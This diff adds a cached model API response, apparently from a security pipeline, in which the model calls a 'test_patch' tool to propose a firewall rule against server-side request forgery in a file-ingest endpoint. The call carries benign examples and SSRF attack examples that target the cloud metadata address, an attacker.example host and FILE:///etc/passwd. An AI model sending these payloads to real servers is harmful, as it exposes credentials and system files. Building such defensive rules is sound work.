@@ -1,0 +1,118 @@
+{
+ "request_sha256": "cbba8504e3a0717f338b5d416fa28c8db1663fe2b88e6aca5815e0747a8640df",
+ "model_requested": "gemini-3.5-flash-lite",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "benign_examples": [
+          {
+           "content_type": "application/json",
+           "target": "/api/v1/ingest/uri",
+           "body": "{\"value\": \"sample.pdf\"}",
+           "method": "POST"
+          },
+          {
+           "method": "POST",
+           "target": "/ingest",
+           "content_type": "application/json",
+           "body": "{\"Value\": \"documents/report.docx\"}"
+          },
+          {
+           "body": "{\"value\": \"data.txt\"}",
+           "target": "/api/ingest",
+           "content_type": "application/json",
+           "method": "POST"
+          }
+         ],
+         "rules": [
+          {
+           "path_match": "any",
+           "conditions": [
+            {
+             "transforms": [
+              "lowercase"
+             ],
+             "target": "ARGS:value",
+             "value": "^(?:[a-z][a-z0-9+.-]*:|//)",
+             "operator": "rx"
+            }
+           ],
+           "methods": [
+            "POST",
+            "PUT"
+           ],
+           "rationale": "Block absolute URLs and schemes in the value parameter to prevent SSRF in the URI artifact loader.",
+           "path": "/"
+          }
+         ],
+         "spec": {
+          "methods": [
+           "POST",
+           "PUT"
+          ],
+          "attacker_inputs": "POST request with JSON body containing 'value' or 'Value' set to absolute URLs or external/internal URIs (HTTP://, http://, FILE://, //).",
+          "vuln_class": "ssrf",
+          "legitimate_traffic": "Submitting relative file paths or local document names (e.g. sample.pdf, documents/report.docx) for ingestion.",
+          "invariant": "URIs passed to load_file_from_uri must be relative or local paths, not absolute URLs or arbitrary external/internal endpoints.",
+          "input_locations": [
+           "json_body"
+          ],
+          "surface_scope": "one_route",
+          "capability": "Perform Server-Side Request Forgery (SSRF) by supplying arbitrary absolute URLs or external/internal URIs to load_file_from_uri."
+         },
+         "attack_examples": [
+          {
+           "target": "/api/v1/ingest/uri",
+           "method": "POST",
+           "body": "{\"Value\": \"HTTP://169.254.169.254/latest/meta-data/\"}",
+           "content_type": "application/json"
+          },
+          {
+           "method": "POST",
+           "target": "/ingest",
+           "body": "{\"value\": \"http://attacker.example/malicious\"}",
+           "content_type": "application/json"
+          },
+          {
+           "method": "POST",
+           "target": "/api/ingest",
+           "content_type": "application/json",
+           "body": "{\"value\": \"FILE:///etc/passwd\"}"
+          }
+         ]
+        },
+        "id": "call_13962501537606337629"
+       },
+       "thoughtSignature": "Et8HCtwHAVjVB3ts+UGRVaLlKNb3cRkeyQHF3BSahpkiwaSmT7hU6iPxR8sw+hXmsn8wTdl7bd1k5t14Nefo2ocSIzFFv1q50Wz/Np453Q3U302eS0apeX5TTHrVcMZXOiPnzK7Vu1zlfMtTu37dd92YFucp1ac2/N2hk5dcVrIbzoXdIDCBhR0vs3anvqfLeALT69FXXe/+DTUHiyRV8oHOvFn5lsCmMLe/fenssGyGhXPESzfAyPJDf3l28QjmxYGAslhqWx4Qoe6mAUlqpoGBKKEVOWzMq5iTpAEVbghvYzFmpl6EuLGJh5/K/2dytQyBLzZ6yT/tVdvZ1tMcKm1M3PRQJmOvwHpzB/gH/eJZzY2DDqEF0SI+ebaGk/yCCoQVDvu7whHIQ/sVpGxfFfol9Rts/NLFsLtPMYgtcnqe3RMGfb2AYnCDs/fr7D0PaKxjXFd7Q2WVmqxT9nKDSZAANtIC8g0eLxRAFreTEmSx/2XIYehsF5aiiijYij/oDxJziacTgcGh40sLD+mBtpTUyrItxs9qqzMiUB2Yvu4MnEMcJPB4fchjhtAGWBF/xVI4TMvA7jq2s3ihI2JKRuddWw71GKp3a3Bpv3oCVYCQXipzqHBW0TdyB23agY5GMbzuC1Ec94KAD+mhoz9S6nr99eujiaowmzL+9Ta0AfT3iKHX4W92ZX/BZupN++K6f3UvMbyIFT5NG2BtKo8bg0EfiE1xr3ziBhaUyklpPOW8j0KseE+qQGJ1+4gE1iDhhsAc7xzpema7YfyJYqGSbwEJ0HOpnSdLSiTndghwZi++D5BU1vYRmGUzAWLmJRN+J54pAWm5QDLYB8I7880Du094jwnZ2UXgJLFjvj5KXEbdAW9z34RuiiP3hibkJSss1bkWzVnjNkIXpxhc0LLAR+NFD7PQglIlWDOlt6Rup0bcPpqVWLpvh7OwHEUKbVsKqVWCS04D3BF3T20/y9GHDQFSN0wsqng958hA7/hSSnIpjv3bF1R16nvz21iPTw/zIp/Uoc53D2OqfdRdhxZmPU28PoWu7uOw/CBQ9L+Zg1bgnjd4ogT5r/bps4z8WqTRFtCWYEgxd5iDK5pFrmibyvqqCjC1Svnzata3HSLdITde8zqCMgFL/GuIhO2UmSo57i8Bx5cwk8SrZbhCiq6YKDTtf+6mceHPVdHBmXxoDnFCFl51oe5IOsM2AXIgTfrQ6q213WnIp1D2+93EbB2h3/jQkKZ0tPiaXx2pSnkyZzLltTizuYFf8NtF3n/s5axI04HejMJkhVDoP6yYiE+uTuL+RyuPBp/jiYjrB1EtzA/ZdQ=="
+      }
+     ],
+     "role": "model"
+    },
+    "finishReason": "STOP",
+    "index": 0,
+    "finishMessage": "Model generated function call(s)."
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 11524,
+   "candidatesTokenCount": 578,
+   "totalTokenCount": 12362,
+   "promptTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 11524
+    }
+   ],
+   "thoughtsTokenCount": 260,
+   "serviceTier": "standard"
+  },
+  "modelVersion": "gemini-3.5-flash-lite",
+  "responseId": "Up8Sa_eHFKeBxs0Pk6XjgAQ"
+ }
+}
